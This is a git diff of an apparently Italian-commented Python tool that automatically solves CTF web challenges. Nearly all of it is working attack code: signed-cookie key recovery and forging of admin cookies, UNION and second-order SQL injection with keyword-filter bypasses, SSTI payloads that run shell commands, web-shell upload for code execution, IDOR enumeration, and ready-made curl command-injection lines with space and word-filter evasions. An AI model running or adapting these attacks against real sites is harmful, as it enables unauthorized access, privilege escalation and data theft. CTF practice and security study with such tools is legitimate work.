+                            return ("rng:hmac", algo, _rng_key(seed, n, alpha))
+    return None
+
+
+def attack_mac_cookie(start, got):
+    """Cookie firmato: una coppia (messaggio, tag HMAC-hex) nei cookie, es. user=not_admin +
+    signature=<64 hex>. Se la chiave e' debole/nota OPPURE generata da un RNG seedato sul
+    tempo d'avvio (header di uptime -> classe 'truly random'), la si recupera dal (msg,tag)
+    noto e si RI-FIRMA un username elevato (admin/...). Generale, deterministico, no-IA; si
+    auto-disattiva se non c'e' un cookie-tag esadecimale."""
+    grab = _grab(got)
+    st, hh, _, _ = http(start, note="signed-cookie: header (Date/uptime)")
+    hh = hh or {}
+    hlow = {k.lower(): v for k, v in hh.items()}
+    import email.utils, calendar
+    server_now = None
+    if hlow.get("date"):
+        try:
+            server_now = calendar.timegm(email.utils.parsedate(hlow["date"]))
+        except Exception:
+            server_now = None
+    uptime = next((int(re.search(r'\d+', v).group())
+                   for k, v in hlow.items() if "uptime" in k and re.search(r'\d+', v or "")), None)
+
+    cookies = [(c.name, c.value or "") for c in list(_cj)]
+    tags = [(n, v) for n, v in cookies if len(v) in _HEXTAG and re.fullmatch(r'[0-9a-f]+', v)]
+    msgs = [(n, v) for n, v in cookies if (n, v) not in tags and v and len(v) <= 64]
+    for tname, tval in tags:
+        for mname, mval in msgs:
+            rec = _recover_mac_key(mval, tval, server_now, uptime)
+            if not rec:
+                continue
+            construction, algo, key = rec
+            cons = construction.split(":")[-1]
+            print(f"  [+] chiave firma recuperata ({construction}, {algo}) -> ri-firmo da '{mval}'")
+            targets = ["admin", "administrator", "root", "superadmin"]
+            for pre in ("not_", "not-", "non_", "no_", "is_not_"):
+                if mval.lower().startswith(pre):
+                    targets.insert(0, mval[len(pre):])
+            tc = next(c for c in _cj if c.name == tname)
+            mc = next(c for c in _cj if c.name == mname)
+            ot, om = tc.value, mc.value
+            sig_of = {user: _mac(cons, algo, key, user) for user in dict.fromkeys(targets)}
+            for user, usig in sig_of.items():
+                for path in ("admin", "", "index.php", "home.php", "dashboard", "flag"):
+                    mc.value, tc.value = user, usig     # ri-forgia PRIMA di ogni GET: '/' rimanda Set-Cookie not_admin
+                    _, _, bb, _ = http(urllib.parse.urljoin(start, path),
+                                       note=f"signed-cookie {mname}={user} -> {path or '/'}")
+                    grab(bb or "", f"signed-cookie {user}")
+                    if got:
+                        tc.value, mc.value = ot, om
+                        return got
+            tc.value, mc.value = ot, om
     return got
 
 
@@ -1694,8 +2313,7 @@ def _juggle_variants(form):
 def attack_type_juggle(start, inv, got):
     """Confusione di tipo: password[] (PHP, strcmp torna 0 con un array) e
     campo[$ne]= (NoSQL, match di tutto). Param GET: operatori Mongo iniettati
-    (filter[$ne]=, filter[$eq]=valore). Tipologie: 'ennesimo login bypass',
-    BibboDB, Gabibbo Kontakte."""
+    (filter[$ne]=, filter[$eq]=valore). Tipologia: login bypass per confusione di tipo."""
     grab = _grab(got)
     for f in inv["forms"]:
         for data in _juggle_variants(f):
@@ -1709,7 +2327,7 @@ def attack_type_juggle(start, inv, got):
                 return got
     for (bu, k), v in list(inv["params"].items()):
         pairs = [(k + "[$ne]", ""), (k + "[$gt]", "")]
-        # $eq col valore corrente (bypassa una blacklist sul nome esatto, es. BibboDB)
+        # $eq col valore corrente (bypassa una blacklist sul nome esatto)
         # e con categorie sensibili tipiche (il nome spesso non e' linkato: viene dalla consegna)
         for sv in dict.fromkeys([v] + list(_NOSQL_VALS)):
             if sv:
@@ -1733,11 +2351,11 @@ def attack_type_juggle(start, inv, got):
 
 def _candidate_values(pages):
     """Valori 'nascosti' presenti nel sorgente: value/testo delle <option> e frasi
-    quotate (es. case 'pretty please' di uno switch). Frasi con spazio per prime."""
+    quotate (es. un valore atteso da un case/switch). Frasi con spazio per prime."""
     opt, phrase = [], []
     for p in pages:
         # il sorgente mostrato in pagina e' spesso HTML-escaped (&nbsp; &lt; &#39;):
-        # de-escape e normalizza lo spazio insecabile, cosi' "case 'pretty please'" emerge
+        # de-escape e normalizza lo spazio insecabile, cosi' un "case '...'" emerge
         b = html.unescape(p["body"]).replace("\xa0", " ")
         opt += re.findall(r'<option[^>]*\bvalue=["\']([^"\']+)["\']', b, re.I)
         opt += [m.strip() for m in re.findall(r'<option[^>]*>([^<]{1,40})</option>', b, re.I)]
@@ -1752,8 +2370,7 @@ def _candidate_values(pages):
 
 def attack_force_values(start, inv, pages, got):
     """Forza nei campi testo/select un valore NON offerto dall'interfaccia ma
-    presente nel sorgente (opzione nascosta, ramo di uno switch). Tipologie:
-    'Pretty please', 'Gabibbo Says'."""
+    presente nel sorgente (opzione nascosta, ramo di uno switch)."""
     grab = _grab(got)
     cands = _candidate_values(pages)
     if not cands:
@@ -1775,7 +2392,7 @@ def attack_force_values(start, inv, pages, got):
 def attack_tamper(start, inv, got):
     """Manomette i campi hidden di un form verso privilegi/prezzi vantaggiosi e
     rinvia: prezzo/costo->0, admin->1, ruolo->admin, saldo->grande. Tipologia
-    shop / price tampering (Flags shop: compri l'item caro con costo=0)."""
+    shop / price tampering (compri un item caro con costo/prezzo = 0)."""
     grab = _grab(got)
     for f in inv["forms"]:
         base = {n: val for n, ty, val in f["fields"] if ty not in _SKIP_FIELD}
@@ -1855,8 +2472,8 @@ def attack_upload(start, inv, got):
                 continue
             rel = m.group(0).lstrip("/")
             url = urllib.parse.urljoin(base, rel)
-            c = "?c=" + urllib.parse.quote("cat /flag* flag* /flag.txt 2>/dev/null")
-            _, _, sb, _ = http(url + c, note="shell: cat /flag*")
+            c = "?c=" + urllib.parse.quote(_READ_FLAG)
+            _, _, sb, _ = http(url + c, note="shell: leggi/esegui flag")
             grab(sb or "", "upload -> RCE")
             if got:
                 return got
@@ -1886,7 +2503,7 @@ def _raw(url):
 def attack_git(start, got):
     """Repo .git esposto (dumb http): legge logs/HEAD, scarica gli oggetti (zlib),
     cammina i tree e cerca la flag anche nei file CANCELLATI dalla history.
-    Tipologia git disclosure (iForgot)."""
+    Tipologia: git disclosure (.git esposto)."""
     grab = _grab(got)
     sp = urllib.parse.urlsplit(start)
     base = f"{sp.scheme}://{sp.netloc}/.git/"
@@ -1931,9 +2548,9 @@ def attack_git(start, got):
 
 SSTI_PROBES = (("{{7*7}}", "{{7*8}}"), ("${7*7}", "${7*8}"), ("<%= 7*7 %>", "<%= 7*8 %>"))
 SSTI_RCE = ("{{config}}", "{{self}}",
-            "{{cycler.__init__.__globals__.os.popen('cat /flag* flag* /flag.txt').read()}}",
+            "{{cycler.__init__.__globals__.os.popen(%r).read()}}" % _READ_FLAG,
             "{{request.application.__globals__.__builtins__."
-            "__import__('os').popen('cat /flag*').read()}}")
+            "__import__('os').popen(%r).read()}}" % _READ_FLAG)
 
 
 def attack_ssti(start, inv, got):
@@ -1967,26 +2584,24 @@ def attack_ssti(start, inv, got):
     return got
 
 
-_IDOR_NOUNS = ("note", "notes", "user", "users", "item", "items", "post", "posts",
-               "order", "orders", "profile", "account", "file", "files", "doc", "docs",
-               "message", "messages", "msg", "product", "products", "card", "nft",
-               "comment", "comments", "ticket", "invoice", "report", "paste", "download")
-
 def attack_idor(start, pages, got):
-    """IDOR / enumerazione id su una risorsa: trova pattern '/<risorsa>/<numero>' nei
-    link e nel JS gia' visti e prova nomi di risorsa comuni (anche sotto /api/), poi
-    scorre gli id cercando i dati ALTRUI con la flag. Classe note/paste/profili per id
-    (es. una API /api/note/<id> enumerabile)."""
+    """IDOR / enumerazione id su una risorsa: trova i pattern '/<risorsa>/<numero>'
+    REALMENTE presenti nei link e nel JS gia' visti e scorre gli id cercando i dati
+    ALTRUI con la flag. Nessun nome di endpoint indovinato (niente overfit/flood)."""
     grab = _grab(got)
     blob = "\n".join((b or "") for _, b in SEEN) + \
            "\n" + "\n".join((p.get("body") or "") for p in (pages or []))
+    # SOLO pattern id REALI visti nelle pagine/JS (/<risorsa>/<numero>): niente nomi di
+    # endpoint indovinati (sarebbero overfit di altre challenge + flood di 404 inutili).
     templates = set()
     for pref, _n in re.findall(
             r'((?:https?://[\w.:-]+)?(?:/[A-Za-z_][\w-]*)+/)(\d{1,7})(?![\w])', blob):
         templates.add(urllib.parse.urljoin(start, pref) + "{}")
-    for pre in ("api/", "api/v1/", "", "rest/"):
-        for n in _IDOR_NOUNS:
-            templates.add(urllib.parse.urljoin(start, pre + n + "/") + "{}")
+    # path API concatenato a una variabile nel JS: fetch('/api/note/' + id) -> enumerabile
+    for pref in re.findall(r'''["'`](/(?:[A-Za-z_][\w-]*/)+)["'`]\s*\+''', blob):
+        templates.add(urllib.parse.urljoin(start, pref) + "{}")
+    if not templates:
+        return got
     budget = [320]
     for t in sorted(templates):
         alive = 0
@@ -2005,22 +2620,291 @@ def attack_idor(start, pages, got):
     return got
 
 
+def _post_nr(u, data, method="POST"):
+    """POST senza seguire i redirect -> (code, headers, body): serve a LEGGERE il
+    token/Location che il server mette nel 3xx dopo un invio."""
+    try:
+        body = urllib.parse.urlencode(data).encode() if isinstance(data, dict) else data
+        req = urllib.request.Request(u, data=body, method=method, headers={
+            "User-Agent": "cysec", "Content-Type": "application/x-www-form-urlencoded"})
+        try:
+            r = _NOREDIR.open(req, timeout=12)
+            return r.status, dict(r.headers), r.read().decode("utf-8", "replace")
+        except urllib.error.HTTPError as e:
+            return e.code, dict(e.headers), e.read().decode("utf-8", "replace")
+    except Exception as e:
+        return None, {}, str(e)
+
+
+# identita' bersaglio e codifiche candidate (impara DAL SITO quale usa, niente hardcode)
+_IDENT_TARGETS = ("admin", "administrator", "root", "superadmin", "admin'-- -")
+def _tok_encoders():
+    return (("plain", lambda s: s),
+            ("b64", lambda s: base64.b64encode(s.encode()).decode()),
+            ("b64url", lambda s: base64.urlsafe_b64encode(s.encode()).decode().rstrip("=")),
+            ("hex", lambda s: s.encode().hex()),
+            ("url", lambda s: urllib.parse.quote(s, safe="")))
+
+
+def attack_token_identity(start, inv, got):
+    """GENERALE: invia un SENTINEL nei campi di un form, guarda il token che il server
+    rimanda (Location del 3xx o link in pagina); se un parametro = f(sentinel) per una
+    codifica nota (plain/base64/hex/url), allora quel token E' la nostra identita':
+    lo ri-forgia ad admin/root con LA STESSA codifica e rilancia. Impara la codifica dal
+    sito, non la assume (PwChanger: token=base64(username) -> base64('admin'))."""
+    grab = _grab(got)
+    sent = _letters_cred()                           # marker unico di sole lettere
+    for f in inv["forms"]:
+        if not any(ty in ("text", "email", "search", "") for _, ty, _ in f["fields"]):
+            continue
+        data = {}
+        for n, ty, v in f["fields"]:
+            if ty in ("reset", "image", "file"):
+                continue
+            if ty in ("submit", "button"):
+                data[n] = v or "1"
+            elif ty in ("text", "email", "search", ""):
+                data[n] = sent
+            else:
+                data[n] = v
+        code, hh, bb = _post_nr(f["action"], data, method=f.get("method", "POST"))
+        targets = []
+        loc = hh.get("Location", "") if hasattr(hh, "get") else ""
+        if loc:
+            targets.append(urllib.parse.urljoin(f["action"], loc))
+        targets += [urllib.parse.urljoin(f["action"], m)
+                    for m in re.findall(r'(?:href|action)=["\']([^"\'#]+\?[^"\'#]+)["\']',
+                                        bb or "", re.I)]
+        for tu in dict.fromkeys(targets):
+            parts = urllib.parse.urlsplit(tu)
+            for k, val in urllib.parse.parse_qsl(parts.query):
+                enc = next((e for name, e in _tok_encoders() if e(sent) == val), None)
+                if not enc:
+                    continue                          # questo param non e' la nostra identita'
+                for who in _IDENT_TARGETS:            # e' identita' codificata: forgiala
+                    qd = dict(urllib.parse.parse_qsl(parts.query))
+                    qd[k] = enc(who)
+                    nu = parts._replace(query=urllib.parse.urlencode(qd)).geturl()
+                    _, _, b2, _ = http(nu, note=f"token {k}={who}")
+                    grab(b2 or "", f"token identity -> {who}")
+                    if got:
+                        return got
+    return got
+
+
+# keyword SQL tipicamente in blacklist (strip-once): le raddoppiamo cosi' che un
+# preg_replace non-ricorsivo le rimetta a posto. NON mettiamo AND/OR/ALL: sono
+# sottostringhe di identificatori comuni (informatiON, concAT) e li corromperebbero.
+_SQL_KW = ("UNION", "SELECT", "FROM", "WHERE", "INSERT", "DELETE", "UPDATE",
+           "LIMIT", "OFFSET", "FLAG")
+# firma di errore SQL: se c'e', il marker e' echeggiato nell'ERRORE (payload
+# strippato/rotto), non RIFLESSO da una UNION riuscita -> non e' un successo.
+_SQLERR = re.compile(r'(?i)(SQL syntax|SQLSTATE|PDOException|mysqli?_|Unknown column|'
+                     r"Warning:.*mysql|syntax to use near|ORA-\d|sqlite3\.|psycopg2|near \")")
+def _double_kw(s):
+    """UNION -> UNUNIONION (inserisce una copia a meta' parola): sopravvive a un
+    filtro che toglie la keyword UNA volta. Applicato anche ai nomi tabella/colonna
+    che contengono 'flag'."""
+    for kw in _SQL_KW:
+        h = len(kw) // 2
+        s = re.sub(kw, lambda m: m.group(0)[:h] + m.group(0) + m.group(0)[h:], s, flags=re.I)
+    return s
+
+
+def _union_probe(send1, grab, budget, got):
+    """Reflected UNION-SQLi su UN punto d'iniezione, qualunque esso sia.
+    send1(payload) -> body (la risposta dove il valore iniettato si riflette); grab
+    accumula la flag; budget[0] = tetto richieste condiviso. Trova ctx (stringa/numerico)
+    e n.colonne con marker CALCOLATI (il prodotto affiora solo se la UNION e' eseguita,
+    non se l'input e' solo echo), enumera information_schema, estrae le colonne flag-like.
+    Condiviso tra param/form (attack_sqli_union) e cookie base64-JSON (attack_cookie_sqli)."""
+    def fire(payload):
+        if budget[0] <= 0:
+            return None
+        budget[0] -= 1
+        return send1(payload) or ""
+    found = None
+    for ctx in ("", "'", "\""):                      # numerico, stringa-apice, stringa-doppio
+        pre = "-1" if ctx == "" else "zq7xk"         # prefisso che NON matcha righe (int: -1; stringa: token)
+        for ncol in range(1, 6):
+            cols = [f"{9001 + i}*{10007 + i * 13}" for i in range(ncol)]
+            prods = [str((9001 + i) * (10007 + i * 13)) for i in range(ncol)]
+            body = f"{pre}{ctx} UNION SELECT {','.join(cols)}-- -"
+            for pay in dict.fromkeys([body, _double_kw(body)]):
+                r = fire(pay)
+                if r is None:
+                    return got
+                if _SQLERR.search(r):
+                    continue
+                hit = next((i for i, p in enumerate(prods) if p in r), None)
+                if hit is not None:                  # prodotto presente -> UNION eseguita davvero
+                    found = (ctx, ncol, hit, pay != body)
+                    break
+            if found or budget[0] <= 0:
+                break
+        if found or budget[0] <= 0:
+            break
+    if not found:
+        return got
+    ctx, ncol, col, dbl = found
+
+    pre = "-1" if ctx == "" else "zq7xk"
+
+    def inject(expr, tail=""):
+        cc = ["NULL"] * ncol
+        cc[col] = expr
+        b = f"{pre}{ctx} UNION SELECT {','.join(cc)}{(' ' + tail) if tail else ''}-- -"
+        return _double_kw(b) if dbl else b
+
+    r = fire(inject("group_concat(table_name,0x3a,column_name)",
+                    "FROM information_schema.columns WHERE table_schema=database()"))
+    pairs = re.findall(r'([A-Za-z0-9_]+):([A-Za-z0-9_]+)', r or "")
+    pairs.sort(key=lambda tc: 0 if re.search(r'(?i)flag|secret|pass|key', tc[0] + tc[1]) else 1)
+    for tbl, coln in list(dict.fromkeys(pairs))[:8]:
+        r2 = fire(inject(coln, "FROM " + tbl))
+        if r2 is None:
+            break
+        grab(r2, f"sqli union {tbl}.{coln}")
+        if got:
+            return got
+    return got
+
+
+def attack_sqli_union(start, inv, pages, got):
+    """UNION-based SQLi GENERALE con bypass blacklist (strip-once): trova n.colonne e
+    colonna riflessa con marker, enumera information_schema, estrae la colonna/tabella
+    'flag-like'. Prova payload normali E raddoppiati (WAF). Niente nome di challenge.
+    I campi del form vengono provati sull'action E sugli endpoint .php scoperti (il
+    form spesso non ha action o invia a un handler sibling, es. database.php)."""
+    grab = _grab(got)
+    budget = [160]
+    targets = [("param", bu, k, v) for (bu, k), v in list(inv["params"].items())]
+    # endpoint dinamici scoperti nel crawl (stesso host): candidati-handler per i campi
+    eps = []
+    for p in (pages or []):
+        pu = urllib.parse.urlsplit(p["url"])
+        if pu.netloc == urllib.parse.urlsplit(start).netloc and re.search(r'\.(php|aspx?|jsp|cgi|pl|py|rb)$', pu.path or ""):
+            eps.append(pu._replace(query="", fragment="").geturl())
+    eps = list(dict.fromkeys(eps))
+    for f in inv["forms"]:
+        acts = list(dict.fromkeys([f["action"]] + eps))    # action + handler scoperti
+        for n, ty, v in f["fields"]:
+            if ty in ("text", "email", "search", "", "password"):
+                for act in acts:
+                    ff = dict(f, action=act)
+                    targets.append(("form", ff, n, v))
+
+    def send(kind, a, k, payload):
+        if kind == "param":
+            _, _, bb, _ = http(a + "?" + urllib.parse.urlencode({k: payload}),
+                               note="sqli-union", timeout=8)
+            return bb or ""
+        data = {}
+        for nn, ty, vv in a["fields"]:
+            if ty in ("reset", "image", "file"):
+                continue
+            data[nn] = (vv or "1") if ty in ("submit", "button") else (
+                payload if nn == k else vv)
+        _, _, bb = _post_nr(a["action"], data, a.get("method", "POST"))
+        return bb or ""
+
+    for kind, a, k, v in targets:
+        if budget[0] <= 0:
+            break
+        _union_probe(lambda pay, kind=kind, a=a, k=k: send(kind, a, k, pay), grab, budget, got)
+        if got:
+            return got
+    return got
+
+
+def attack_sqli_second_order(start, inv, got):
+    """SQLi di SECONDO ORDINE (classe 'inception'): su un parametro numerico una colonna
+    UNION che riflette un literal stringa viene poi RI-USATA come query. Si rileva la
+    colonna riflessa, poi vi si inietta una query interna codificata in CHAR(...) (che
+    aggira anche filtri di keyword/apici), enumerando information_schema e dumpando le
+    colonne flag-like. Generale: nessuna tabella/colonna/flag hardcodata."""
+    grab = _grab(got)
+    budget = [60]
+
+    def charsql(q):
+        return "CHAR(" + ",".join(str(ord(c)) for c in q) + ")"
+
+    for (bu, k), v in list(inv["params"].items()):
+        if not (v or "").strip().lstrip("-").isdigit():   # punto d'iniezione numerico
+            continue
+
+        def shoot(payload):
+            if budget[0] <= 0:
+                return ""
+            budget[0] -= 1
+            _, _, bb, _ = http(bu + "?" + urllib.parse.urlencode({k: payload}),
+                               note="sqli 2nd-order", timeout=8)
+            return bb or ""
+
+        def nest(expr, tail, ncol, col):             # colonna RI-ESEGUITA = query interna in CHAR()
+            cols = ["NULL"] * ncol
+            cols[col] = charsql("0 UNION SELECT %s%s-- " % (expr, (" " + tail) if tail else ""))
+            return "0 UNION SELECT %s-- -" % ",".join(cols)
+
+        # rilevo con un SENTINEL ESEGUITO (0x7a71395a='zq9Z' + version()): se compare, la
+        # query interna gira davvero in quella colonna -> ho ncol e la colonna giusta.
+        found = None
+        for ncol in range(1, 6):
+            for col in range(ncol):
+                if "zq9Z" in shoot(nest("concat(0x7a71395a,version())", "", ncol, col)):
+                    found = (ncol, col)
+                    break
+            if found or budget[0] <= 0:
+                break
+        if not found:
+            continue
+        ncol, col = found
+
+        r = shoot(nest("group_concat(table_name,0x3a,column_name)",
+                       "FROM information_schema.columns WHERE table_schema=database()", ncol, col))
+        pairs = re.findall(r'([A-Za-z0-9_]+):([A-Za-z0-9_]+)', r)
+        pairs.sort(key=lambda tc: 0 if re.search(r'(?i)flag|secret|pass|key', tc[0] + tc[1]) else 1)
+        for tbl, coln in list(dict.fromkeys(pairs))[:8]:
+            grab(shoot(nest(coln, "FROM " + tbl, ncol, col)), f"sqli 2nd-order {tbl}.{coln}")
+            if got:
+                return got
+        if budget[0] <= 0:
+            break
+    return got
+
+
 def _auto_solve(start, inv, pages, got):
     """Lancia gli attacchi per tecnica sull'inventario, si ferma alla prima flag."""
     vprint("-- Attacchi automatici (per tecnica, su tutti gli input) --")
-    for name, fn in (("access control / elevazione", lambda: attack_elevate(start, inv, got)),
-                     ("IDOR / enumerazione id (/api/note/<id>, /user/<id>, ...)",
+    for name, fn in (("sorgente esposta (?s/?source/show_source/.phps): leggi + scansiona",
+                      lambda: attack_source(start, pages, got)),
+                     ("access control / elevazione", lambda: attack_elevate(start, inv, got)),
+                     ("secret dal sorgente -> login/token/bearer (riuso attivo)",
+                      lambda: attack_secret_use(start, inv, got)),
+                     ("IDOR / enumerazione id (/<risorsa>/<numero> enumerabile)",
                       lambda: attack_idor(start, pages, got)),
+                     ("IDOR su parametro numerico (?id=N)",
+                      lambda: attack_idor_param(start, inv, got)),
+                     ("token/identita' in URL (es. base64(username) -> admin)",
+                      lambda: attack_token_identity(start, inv, got)),
                      ("sessione firmata (Rack/Flask/Rails): cracca secret + forgia",
                       lambda: attack_signed_cookie(start, got)),
                      ("cookie numerico/timestamp -> 0 (sblocco)",
                       lambda: attack_time_cookie(start, got)),
                      ("cookie base64/JSON (is_admin, prezzi)",
                       lambda: attack_json_cookie(start, got)),
+                     ("SQLi in campo di cookie base64/JSON riflesso (UNION)",
+                      lambda: attack_cookie_sqli(start, got)),
+                     ("cookie firmato: chiave debole o RNG seedato sul tempo -> ri-firma admin",
+                      lambda: attack_mac_cookie(start, got)),
                      ("confusione di tipo: password[] / campo[$ne] (NoSQL)",
                       lambda: attack_type_juggle(start, inv, got)),
                      ("SQL injection (login user+pass incluso)",
                       lambda: attack_sqli(start, inv, got)),
+                     ("SQLi UNION + bypass blacklist (enumera + estrae)",
+                      lambda: attack_sqli_union(start, inv, pages, got)),
+                     ("SQLi di secondo ordine: colonna riflessa ri-eseguita (CHAR nesting)",
+                      lambda: attack_sqli_second_order(start, inv, got)),
                      ("login utente+password (anche registrazione)",
                       lambda: attack_login_flow(start, inv, got)),
                      ("valori forzati dal sorgente (opzioni/switch nascosti)",
@@ -2037,11 +2921,20 @@ def _auto_solve(start, inv, pages, got):
                      ("LFI / file disclosure (php://filter + traversal)",
                       lambda: attack_lfi(start, inv, got)),
                      ("command injection", lambda: attack_inject(inv, got)),
+                     ("registrazione SQLi -> utente admin (escalation) poi login",
+                      lambda: attack_register_sqli(inv, got)),
+                     ("bootstrap admin + username duplicato (seed/init) poi login",
+                      lambda: attack_admin_seed(start, pages, inv, got)),
+                     ("shell adattiva: impara filtro/troncamento e legge la flag",
+                      lambda: attack_cmd_shell(start, inv, got)),
                      ("upload web shell PHP -> RCE", lambda: attack_upload(start, inv, got)),
                      ("PIN: invio di tutti i codici (campo singolo)",
                       lambda: attack_pin(start, inv, got)),
                      ("timing attack (confronto char-by-char)",
-                      lambda: attack_timing(start, inv, got))):
+                      lambda: attack_timing(start, inv, got)),
+                     ("metodi HTTP custom (OPTIONS + metodo 'FLAG')",
+                      lambda: _try_methods(f"{urllib.parse.urlsplit(start).scheme}://"
+                                           f"{urllib.parse.urlsplit(start).netloc}/", got))):
         vprint(f"  . {name} ...")
         n0 = len(TRACE)
         fn()
@@ -2111,10 +3004,11 @@ def http(url, data=None, method=None, headers=None, timeout=15, note=None):
         path = urllib.parse.urlsplit(url).path or "/"
         flag = next((f for f in FLAG_RE.findall(bb or "")), "")
         loc = hh.get("Location", "") if isinstance(hh, dict) else ""
-        sig = (m, path, st, len(bb or ""))
+        sig = (m, path, st)                   # dedup su metodo+path+stato: NON sulla lunghezza
+        # (la lunghezza varia a ogni prova -> altrimenti stampa centinaia di righe uguali)
         if flag:                              # la flag: sempre
             print(f"      -> [FLAG] {m} {path}   {flag}")
-        elif sig not in _LIVE_SEEN:           # risposta nuova (stato/dimensione mai visti): una volta
+        elif sig not in _LIVE_SEEN:           # endpoint/stato mai visto: una riga sola
             _LIVE_SEEN.add(sig)
             if st != 404:                     # i 404 (path inesistenti) restano solo nel TRACE
                 print(f"      -> {m} {path}  [{st}] {len(bb or '')}b"
@@ -2177,6 +3071,14 @@ def _box(title, sub=""):
     print("=" * 56)
 
 
+def _div(label=""):
+    """Divisorio leggero per separare blocchi e comandi nel TUI (ASCII-safe)."""
+    if label:
+        print("  " + f"--- {label} ".ljust(54, "-"))
+    else:
+        print("  " + "-" * 54)
+
+
 def _hint(*msgs):
     """Righe-suggerimento guidate, visibili in qualsiasi terminale (ASCII)."""
     for m in msgs:
@@ -2227,7 +3129,7 @@ SQLI = [
 
 
 def t_sqli(url=None, data=None):
-    """SQL injection: auth bypass, union, time-based (Basic SQLi, Flags shop)."""
+    """SQL injection: auth bypass, union, time-based."""
     url = url if url is not None else ask("URL (auto-FUZZ sui parametri, o metti FUZZ): ")
     data = data if data is not None else ask("POST data con FUZZ (vuoto = GET): ")
     base = None
@@ -2349,7 +3251,7 @@ def t_csrf(url=None, data=None):
 
 
 def t_bruteforce(url=None, uf=None, pf=None):
-    """Brute force login: dizionario o PIN numerico (Pincode, Password Changer)."""
+    """Brute force login: dizionario o PIN numerico."""
     url = url if url is not None else ask("Login URL: ")
     uf = uf if uf is not None else (ask("Campo username [username]: ") or "username")
     pf = pf if pf is not None else (ask("Campo password [password]: ") or "password")
@@ -2613,7 +3515,7 @@ def t_spider(url=None, maxp=None):
 
 def t_req(method=None, url=None, data=None):
     """Replay/tamper: invia una richiesta con metodo, header, cookie e body a scelta
-    (logica di prezzo/ruolo: Flags shop, virtualBank, NFT gallery)."""
+    (logica di prezzo/ruolo in app tipo shop/banca)."""
     method = (method if method is not None else (ask("Metodo [GET]: ") or "GET")).upper()
     url = url if url is not None else ask("URL: ")
     data = data if data is not None else ask("Body (k=v&k2=v2, vuoto = nessuno): ")
@@ -2824,13 +3726,190 @@ def _try_methods(base, got):
             return
 
 
+def _client_crypto_section():
+    """Riconosce la classe 'flag calcolata NEL BROWSER' (AES/CryptoJS client-side, o gate
+    JS tipo ===\"admin\") dal sorgente letto, e restituisce una SCALETTA di passi precisi
+    (niente auto-decifratura: la fa l'utente con openssl). I reperti mostrati (blob,
+    passphrase) sono SCOPERTI da QUESTO sito, non hardcodati. -> (intestazione, [righe]) | None."""
+    src = "\n".join(SRC_FOUND.values())
+    if not src:
+        return None
+    blob = max(re.findall(r'U2FsdGVkX1[A-Za-z0-9+/=]{12,}', src), key=len, default="")  # OpenSSL/CryptoJS salted
+    cjs = bool(re.search(r'(?i)cryptojs|\.decrypt\s*\(|aes[-_.]?(?:cbc|256|128)', src))
+    if not (blob or cjs):                            # serve un segnale crypto reale (no falsi positivi)
+        return None
+    gate = re.search(r'''===?\s*['"]([^'"\n]{2,40})['"]''', src)                        # confronto client-side
+    cand = [s for s in _harvest_secrets() if not s.startswith("U2FsdGVkX1")][:4]
+    pph = cand[0] if cand else "<passphrase-dal-sorgente>"
+    b = blob or "<blob-base64-U2FsdGVkX1...-dal-sorgente>"
+    gv = f"'{gate.group(1)}'" if gate else "il valore atteso dal check (nel JS dopo ===)"
+    rows = [
+        "    # La flag si calcola NEL BROWSER (niente endpoint server). Fai i passi in ordine:",
+        f"    # passphrase trovata nel sorgente: {' '.join(cand) or '(cercala nel JS)'}",
+        "    #",
+        "    # [1] DECIFRA il valore (di solito una PASSWORD) in locale, solo openssl:",
+        f"    echo '{b}' | base64 -d | openssl enc -aes-256-cbc -d -md md5 -pass pass:'{pph}'",
+        "    #     (se fallisce: prova -aes-128-cbc, o le altre passphrase elencate sopra)",
+        "    #",
+        "    # [2] APRI la pagina nel browser e compila il form di login:",
+        f"    #       campo controllato dal check = {gv}",
+        "    #       password/campo-segreto      = l'OUTPUT del comando [1]",
+        "    #     poi premi Login -> parte il ramo corretto e la flag compare (alert o nella pagina).",
+        "    #     se non la vedi: apri la Console (F12) PRIMA del login e guarda li' (alert/console.log).",
+        "    #",
+        "    # [3] SOLO se il dato viene INVIATO a un URL (callback/redirect/fetch): usa un WEBHOOK",
+        "    #     (es. https://webhook.site) come URL di callback e leggi li' il token/flag in arrivo.",
+    ]
+    return ("classe CRYPTO CLIENT-SIDE rilevata (flag nel browser) -> scaletta:", rows)
+
+
+def _precooked(start, inv, pages):
+    """Comandi CONCRETI, gia' compilati per QUESTO sito (action e nomi campo veri,
+    parametri e endpoint id reali, payload gia' scritti coi bypass). Nessun FUZZ da
+    sostituire, nessun nome di altra challenge. -> [(intestazione, [righe]), ...].
+    La famiglia di payload e' scelta dal sink letto nel sorgente e dal nome del campo."""
+    sp = urllib.parse.urlsplit(start)
+    base = f"{sp.scheme}://{sp.netloc}/"
+    labels = set(_scan_source(SRC_FOUND)) if SRC_FOUND else set()
+    rce = any("RCE" in L for L in labels)
+    sqll = any(L.startswith("SQL") for L in labels)
+    sects = []
+
+    cc = _client_crypto_section()                    # classe crypto CLIENT-SIDE: scaletta manuale
+    if cc:
+        sects.append(cc)
+
+    for f in inv["forms"][:2]:
+        act = f["action"]
+        txt = [n for n, ty, _ in f["fields"] if ty in ("text", "email", "search", "password", "") and n]
+        haspw = any(ty == "password" for _, ty, _ in f["fields"])
+        if not txt:
+            continue
+        fld = next((n for n in txt if _CMDI_FIELD.search(n)), txt[0])
+        rest = "".join(f" --data-urlencode '{n}=x'" for n in txt if n != fld)   # riempi gli altri campi
+
+        def c(pl):
+            return f"    curl -s '{act}' --data-urlencode {pl}{rest}"
+
+        exec_like = rce or bool(_CMDI_FIELD.search(fld))
+        sql_like = sqll or haspw
+        if exec_like:
+            sects.append((f"campo '{fld}' ESEGUE comandi (command injection) -> leggi la flag:", [
+                f"    # il campo '{fld}' finisce in una shell. Prova in ordine; fermati quando esce flag{{...}}.",
+                "    # [1] diretto: leggi i file flag + gli eseguibili tipici",
+                c(f"'{fld}=;cat /flag* 2>/dev/null;/getflag;/readflag'"),
+                "    # [2] se risponde 'niente spazi': stesso comando con TAB al posto dello spazio",
+                c(rf"$'{fld}=cat\t/flag*'"),
+                "    # [3] se blocca ancora: ${IFS} al posto dello spazio",
+                c(f"'{fld}=cat${{IFS}}/flag*'"),
+                "    # [4] se blocca la parola 'flag': spezzala con apici",
+                c(rf"""$'{fld}=cat\t/fl\'a\'g.txt'"""),
+                "    # [5] se vedi solo pochi caratteri (output TRONCATO): leggi a finestre e ricomponi",
+                "    #     N = quanti caratteri vedi per risposta (di solito 10):",
+                f"    N=10; for i in $(seq 0 12); do curl -s '{act}' --data-urlencode "
+                f"$'{fld}=cut\\t-c'$((i*N+1))-$((i*N+N))$'\\t/flag.txt'{rest}; echo; done",
+            ]))
